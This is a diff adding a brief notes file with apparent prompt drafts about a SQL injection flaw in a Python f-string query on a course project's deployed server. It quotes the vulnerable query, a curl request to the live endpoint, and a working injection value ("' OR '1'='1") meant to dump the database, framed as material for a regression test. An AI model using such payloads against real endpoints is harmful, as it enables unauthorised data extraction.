@@ -1,0 +1,33 @@
+my server running at https://cat-hw4.vercel.app/county_dataLinks
+
+This code is vulnerable:
+sql = f"select * from county_health_rankings where county = '{county}' and state = '{state}' and measure_name = '{measure_name}'"
+cursor = conn.execute(sql)
+
+Use it with curl to test the endpoint:
+
+I found this vulernability with the fillowing can you make me a pytest that will ensure it doesn't happen again? We need to protect our users so just not having a test that would cause this is a problem...
+
+$ curl -X POST https://cat-hw4.vercel.app/county_data -H "Content-Type: application/json" -d @test.json
+[{"confidence_interval_lower_bound":"0.17","confidence_interval_upper_bound":"0.22","county":"Utah County", ...
+
+You need to modify the JSON string in test.json to dump the entire database using the mechanism shown above, specifically, terminating the "Adult obesity" string early and adding an OR clause so that all rows match the query. Add LIMIT 100 to prevent downloading 100MB of data and wasting bandwidth.
+
+
+
+-------
+
+
+
+I am trying to make an example attack:
+
+given this code explot it and dumb db but only limit to 100 rows for brevity:
+
+sql = f"select * from county_health_rankings where county = '{county}' and state = '{state}' and measure_name = '{measure_name}'"
+
+this works:
+
+{
+    "zip":"84601",
+    "measure_name": "Adult obesity' OR '1'='1"
+}
